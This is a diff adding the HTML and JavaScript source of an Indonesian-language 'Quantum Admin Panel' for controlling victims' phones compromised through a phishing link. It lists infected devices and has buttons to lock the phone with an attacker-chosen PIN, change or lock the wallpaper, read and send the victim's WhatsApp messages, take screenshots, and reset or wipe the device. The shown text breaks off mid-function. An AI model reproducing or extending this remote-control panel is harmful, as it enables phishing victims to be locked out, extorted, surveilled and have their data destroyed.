@@ -1,0 +1,632 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Quantum Admin Panel</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            font-family: 'Poppins', 'Segoe UI', system-ui, -apple-system, sans-serif;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+
+        .header {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 24px;
+            padding: 25px 30px;
+            margin-bottom: 25px;
+            border: 1px solid rgba(0,255,157,0.3);
+            box-shadow: 0 8px 32px rgba(0,0,0,0.3);
+        }
+
+        .header h1 {
+            font-size: 28px;
+            background: linear-gradient(135deg, #00ff9d, #00b8ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .header h1 span {
+            background: linear-gradient(135deg, #ff3366, #ff6b6b);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .header p {
+            color: #888;
+            margin-top: 8px;
+            font-size: 14px;
+        }
+
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+
+        .stat-card {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 20px;
+            border: 1px solid rgba(0,255,157,0.2);
+            transition: 0.3s;
+        }
+
+        .stat-card:hover {
+            border-color: #00ff9d;
+            transform: translateY(-3px);
+        }
+
+        .stat-card h3 {
+            font-size: 13px;
+            color: #888;
+            letter-spacing: 1px;
+            margin-bottom: 10px;
+        }
+
+        .stat-card .value {
+            font-size: 32px;
+            font-weight: bold;
+            background: linear-gradient(135deg, #00ff9d, #00b8ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .section-title {
+            font-size: 18px;
+            margin-bottom: 20px;
+            color: #fff;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .section-title::before {
+            content: '';
+            width: 4px;
+            height: 20px;
+            background: #00ff9d;
+            border-radius: 2px;
+        }
+
+        .victims-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+
+        .victim-card {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 18px;
+            cursor: pointer;
+            transition: all 0.3s;
+            border: 1px solid rgba(255,255,255,0.1);
+            position: relative;
+        }
+
+        .victim-card:hover {
+            transform: translateY(-5px);
+            border-color: #00ff9d;
+            box-shadow: 0 10px 30px rgba(0,255,157,0.2);
+        }
+
+        .victim-card.selected {
+            border-color: #ff3366;
+            background: rgba(255,51,102,0.1);
+        }
+
+        .victim-status {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background: #00ff9d;
+            box-shadow: 0 0 8px #00ff9d;
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.4; }
+        }
+
+        .victim-status.offline {
+            background: #666;
+            box-shadow: none;
+            animation: none;
+        }
+
+        .victim-brand {
+            font-size: 16px;
+            font-weight: bold;
+            color: #00ff9d;
+            margin-bottom: 5px;
+        }
+
+        .victim-model {
+            font-size: 12px;
+            color: #fff;
+            margin-bottom: 8px;
+        }
+
+        .victim-id {
+            font-size: 9px;
+            color: #555;
+            font-family: monospace;
+            margin-top: 8px;
+        }
+
+        .victim-time {
+            font-size: 9px;
+            color: #444;
+            margin-top: 5px;
+        }
+
+        .badge-online {
+            background: #00ff9d;
+            color: #0a0e27;
+            font-size: 8px;
+            padding: 2px 6px;
+            border-radius: 20px;
+            margin-left: 8px;
+        }
+
+        .control-panel {
+            display: none;
+            margin-top: 30px;
+        }
+
+        .control-panel.active {
+            display: block;
+        }
+
+        .selected-info {
+            background: rgba(0,255,157,0.1);
+            border-radius: 16px;
+            padding: 15px 20px;
+            margin-bottom: 25px;
+            border: 1px solid rgba(0,255,157,0.3);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+
+        .selected-info span {
+            color: #00ff9d;
+            font-family: monospace;
+        }
+
+        .controls-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(320px, 1fr));
+            gap: 25px;
+        }
+
+        .card {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 22px;
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .card h3 {
+            font-size: 16px;
+            margin-bottom: 18px;
+            color: #fff;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .flex-row {
+            display: flex;
+            gap: 10px;
+            flex-wrap: wrap;
+            margin-bottom: 12px;
+        }
+
+        input, textarea, select {
+            background: rgba(0,0,0,0.4);
+            border: 1px solid rgba(255,255,255,0.15);
+            border-radius: 12px;
+            padding: 12px 15px;
+            color: #fff;
+            font-size: 14px;
+            width: 100%;
+            outline: none;
+            transition: 0.2s;
+        }
+
+        input:focus, textarea:focus {
+            border-color: #00ff9d;
+        }
+
+        button {
+            background: rgba(0,255,157,0.15);
+            border: 1px solid #00ff9d;
+            border-radius: 12px;
+            padding: 10px 18px;
+            color: #00ff9d;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.2s;
+            font-size: 13px;
+        }
+
+        button:hover {
+            background: #00ff9d;
+            color: #0f0c29;
+        }
+
+        .danger-btn {
+            border-color: #ff3366;
+            color: #ff3366;
+            background: rgba(255,51,102,0.1);
+        }
+
+        .danger-btn:hover {
+            background: #ff3366;
+            color: white;
+        }
+
+        .image-preview {
+            max-width: 80px;
+            max-height: 80px;
+            border-radius: 12px;
+            margin: 10px 0;
+        }
+
+        .wa-messages {
+            background: rgba(0,0,0,0.3);
+            border-radius: 12px;
+            padding: 12px;
+            max-height: 250px;
+            overflow-y: auto;
+            margin-top: 12px;
+        }
+
+        .wa-msg {
+            background: rgba(255,255,255,0.05);
+            padding: 10px;
+            margin-bottom: 8px;
+            border-radius: 10px;
+            font-size: 11px;
+        }
+
+        .log-area {
+            background: rgba(0,0,0,0.4);
+            border-radius: 16px;
+            padding: 15px;
+            height: 120px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+            font-size: 11px;
+            color: #0f0;
+            margin-top: 25px;
+        }
+
+        .auth-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.95);
+            backdrop-filter: blur(8px);
+            z-index: 10000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .auth-overlay.hidden {
+            display: none;
+        }
+
+        .auth-box {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 28px;
+            padding: 35px;
+            width: 380px;
+            border: 1px solid rgba(0,255,157,0.3);
+            text-align: center;
+        }
+
+        .auth-box h3 {
+            color: #00ff9d;
+            margin-bottom: 10px;
+        }
+
+        .auth-box p {
+            color: #888;
+            font-size: 13px;
+            margin-bottom: 20px;
+        }
+
+        .auth-box input {
+            margin-bottom: 15px;
+        }
+
+        .auth-box button {
+            width: 100%;
+            padding: 12px;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            padding: 20px;
+            border-top: 1px solid rgba(255,255,255,0.05);
+        }
+
+        .footer p {
+            font-size: 11px;
+            color: #555;
+            letter-spacing: 1px;
+        }
+
+        ::-webkit-scrollbar {
+            width: 6px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: rgba(255,255,255,0.05);
+            border-radius: 10px;
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: #00ff9d;
+            border-radius: 10px;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <h1>☠️ QUANTUM <span>ADMIN PANEL</span> ☠️</h1>
+        <p>Full Remote Control System | Pilih HP korban, verifikasi, lalu kontrol</p>
+    </div>
+
+    <div class="stats">
+        <div class="stat-card"><h3>TOTAL VICTIMS</h3><div class="value" id="totalVictims">0</div></div>
+        <div class="stat-card"><h3>🟢 ONLINE</h3><div class="value" id="onlineCount">0</div></div>
+        <div class="stat-card"><h3>🔒 LOCKED</h3><div class="value" id="lockedCount">0</div></div>
+        <div class="stat-card"><h3>⚡ ACTIVE SESSIONS</h3><div class="value" id="activeCount">0</div></div>
+    </div>
+
+    <div class="section-title">📱 CONNECTED DEVICES</div>
+    <div id="victimsGrid" class="victims-grid">
+        <div style="color:#666; text-align:center; grid-column:1/-1; padding:40px;">⏳ Menunggu korban klik link phising...</div>
+    </div>
+
+    <div id="controlPanel" class="control-panel">
+        <div class="selected-info" id="selectedInfo"></div>
+
+        <div class="controls-grid">
+            <div class="card">
+                <h3>🖼️ WALLPAPER CONTROL</h3>
+                <div class="flex-row">
+                    <input type="file" id="galleryInput" accept="image/*" style="flex:1;">
+                    <button onclick="uploadFromGallery()">📤 PILIH</button>
+                </div>
+                <div id="imagePreview"></div>
+                <div class="flex-row">
+                    <button onclick="changeWallpaper()">🎨 GANTI WALLPAPER</button>
+                    <button onclick="lockWallpaper()" class="danger-btn">🔒 LOCK WALLPAPER</button>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔒 LOCK SCREEN</h3>
+                <input type="text" id="lockMessage" placeholder="Pesan di layar korban" value="⚠️ DEVICE LOCKED BY ADMIN">
+                <input type="text" id="lockPassword" placeholder="PIN (contoh: 123456)">
+                <button onclick="setLockScreen()" class="danger-btn" style="width:100%">🔒 LOCK HP + SET PIN</button>
+            </div>
+
+            <div class="card">
+                <h3>💬 WHATSAPP</h3>
+                <button onclick="getWAMessages()" style="width:100%; margin-bottom:10px;">📥 AMBIL PESAN WA</button>
+                <input type="text" id="waTarget" placeholder="Nomor target (628xxx)">
+                <textarea id="waMessage" rows="2" placeholder="Isi pesan..."></textarea>
+                <button onclick="sendWAMessage()" style="width:100%">✉️ KIRIM PESAN</button>
+                <div id="waMessagesDisplay" class="wa-messages">
+                    <div style="color:#666;">Klik ambil pesan</div>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>💣 EXTREME ACTIONS</h3>
+                <div class="flex-row">
+                    <button onclick="resetDevice()" class="danger-btn">💣 RESET HP</button>
+                    <button onclick="wipeData()" class="danger-btn">🗑️ WIPE DATA</button>
+                    <button onclick="takeScreenshot()">📸 SCREENSHOT</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="log-area" id="logArea">
+            [*] Quantum Admin Panel Ready<br>
+            [*] Pilih HP korban di atas untuk memulai<br>
+            [*] © Quantum V14.0
+        </div>
+    </div>
+
+    <div class="footer">
+        <p>━━━━━━━━━━━━━━━━━━━━━━━━━━━</p>
+        <p>BY ASVIN</p>
+        <p>━━━━━━━━━━━━━━━━━━━━━━━━━━━</p>
+    </div>
+</div>
+
+<div id="authOverlay" class="auth-overlay">
+    <div class="auth-box">
+        <h3>🔐 VERIFIKASI AKSES</h3>
+        <p>Masukkan link phising untuk mengontrol device ini</p>
+        <input type="text" id="authPhisingLink" placeholder="https://domain-anda.com/phising.html">
+        <button onclick="verifyAndControl()">VERIFIKASI & KONTROL</button>
+        <div id="authError" style="color:#ff3366; font-size:12px; margin-top:12px;"></div>
+    </div>
+</div>
+
+<script>
+    let victims = [];
+    let selectedVictim = null;
+    let selectedImageData = null;
+
+    function loadVictims() {
+        const stored = localStorage.getItem('quantum_victims_list');
+        if(stored) victims = JSON.parse(stored);
+        
+        victims.forEach(victim => {
+            const heartbeat = localStorage.getItem('quantum_heartbeat_' + victim.id);
+            if(heartbeat) {
+                const hb = JSON.parse(heartbeat);
+                const lastSeen = new Date(hb.lastSeen);
+                const now = new Date();
+                victim.status = (now - lastSeen) < 45000 ? 'online' : 'offline';
+            } else victim.status = 'offline';
+        });
+        
+        updateUI();
+    }
+
+    function updateUI() {
+        document.getElementById('totalVictims').innerText = victims.length;
+        document.getElementById('onlineCount').innerText = victims.filter(v => v.status === 'online').length;
+        document.getElementById('lockedCount').innerText = victims.filter(v => v.lockPassword).length;
+        document.getElementById('activeCount').innerText = victims.filter(v => v.status === 'online').length;
+        
+        const grid = document.getElementById('victimsGrid');
+        if(victims.length === 0) {
+            grid.innerHTML = '<div style="color:#666; text-align:center; grid-column:1/-1; padding:40px;">📱 Belum ada korban yang klik link phising</div>';
+            return;
+        }
+        
+        grid.innerHTML = victims.map(victim => `
+            <div class="victim-card ${selectedVictim === victim.id ? 'selected' : ''}" onclick="selectVictim('${victim.id}')">
+                <div class="victim-status ${victim.status === 'online' ? '' : 'offline'}"></div>
+                <div class="victim-brand">📱 ${victim.brand || 'Unknown Device'}</div>
+                <div class="victim-model">${victim.model || 'Device'}</div>
+                <div class="victim-id">🆔 ${victim.id.substring(0, 25)}...</div>
+                <div class="victim-time">📅 ${new Date(victim.installedAt).toLocaleString()}</div>
+                ${victim.status === 'online' ? '<span class="badge-online">ONLINE</span>' : '<span style="color:#666; font-size:8px;">OFFLINE</span>'}
+            </div>
+        `).join('');
+    }
+
+    function selectVictim(victimId) {
+        selectedVictim = victimId;
+        updateUI();
+        document.getElementById('authOverlay').classList.remove('hidden');
+        document.getElementById('authError').innerHTML = '';
+        document.getElementById('authPhisingLink').value = '';
+        addLog(`🔐 Memilih korban: ${victimId.substring(0, 20)}...`);
+    }
+
+    function verifyAndControl() {
+        const link = document.getElementById('authPhisingLink').value;
+        if(!link) {
+            document.getElementById('authError').innerHTML = '❌ Masukkan link phising!';
+            return;
+        }
+        
+        localStorage.setItem('quantum_active_phising_link', link);
+        document.getElementById('authOverlay').classList.add('hidden');
+        document.getElementById('controlPanel').classList.add('active');
+        
+        const victim = victims.find(v => v.id === selectedVictim);
+        if(victim) {
+            document.getElementById('selectedInfo').innerHTML = `
+                🎯 <strong>MENGONTROL:</strong> ${victim.brand} ${victim.model} &nbsp;|&nbsp;
+                🆔 <span>${victim.id.substring(0, 30)}</span>
+            `;
+        }
+        addLog(`✅ Verifikasi sukses! Mulai mengontrol device`);
+    }
+
+    function sendCommand(action, params = {}) {
+        if(!selectedVictim) { addLog("❌ Pilih korban dulu!"); return false; }
+        const command = { action, params, timestamp: new Date().toISOString() };
+        localStorage.setItem('quantum_command_' + selectedVictim, JSON.stringify(command));
+        addLog(`📡 Mengirim command: ${action}`);
+        return true;
+    }
+
+    function addLog(msg) {
+        const log = document.getElementById('logArea');
+        const time = new Date().toLocaleTimeString();
+        log.innerHTML += `\n[${time}] ${msg}`;
+        log.scrollTop = log.scrollHeight;
+    }
+
+    document.getElementById('galleryInput').addEventListener('change', function(e) {
+        const file = e.target.files[0];
+        if(file) {
+            const reader = new FileReader();
+            reader.onload = function(event) {
+                selectedImageData = event.target.result;
+                document.getElementById('imagePreview').innerHTML = `<img src="${selectedImageData}" class="image-preview"><br><small>✅ Foto siap</small>`;
+            };
+            reader.readAsDataURL(file);
+        }
+    });
+
+    function uploadFromGallery() {
+        if(!selectedImageData) addLog("❌ Pilih foto dulu!");
+        else addLog("✅ Foto siap dipasang");
+    }
+
+    function changeWallpaper() {
+        if(!selectedImageData) { addLog("❌ Pilih foto dari galeri dulu!"); return; }
+        sendCommand('CHANGE_WALLPAPER', { imageData: selectedImageData });
+        addLog("🖼️ Mengganti wallpaper korban...");
+    }
+
+    function lockWallpaper() { 
+        sendCommand('LOCK_WALLPAPER', {}); 
+        addLog("🔒 Mengunci wallpaper korban"); 
+    }
+    
+    function setLockScreen() {
+        const msg = document.getElementById('lockMessage').value;
+        const pin = document.getElementById('lockPassword').value;
+        if(!pin) { addLog("❌ Isi PIN!"); return; }
+        sendCommand('SET_LOCK_SCREEN', { message: msg, password: pin });
+        addLog(`🔒 Lock screen korban dengan PIN: ${pin}`);
+    }
+    
+    function getWAMessages() { 
+        sendCommand('GET_WA_MESSAGES', {}); 
+        addLog("💬 Mengambil pesan WhatsApp korban...");
+        
+        setTimeout(() => {
+            const responses = JSON.parse(localStorage.getItem('quantum_responses') || '[]');
+ 
